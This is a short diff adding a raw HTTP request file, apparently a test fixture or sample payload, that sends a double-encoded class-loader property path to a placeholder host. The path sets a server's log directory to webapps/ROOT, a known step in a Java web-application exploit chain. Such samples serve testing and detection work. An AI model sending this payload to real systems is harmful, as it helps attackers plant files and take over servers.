@@ -1,0 +1,4 @@
+GET /a?file=class.module.classLoader.resources.context.parent.pipeline.first.directory%253Dwebapps%252FROOT HTTP/1.1
+Host: demo.example.com
+Connection: close
+
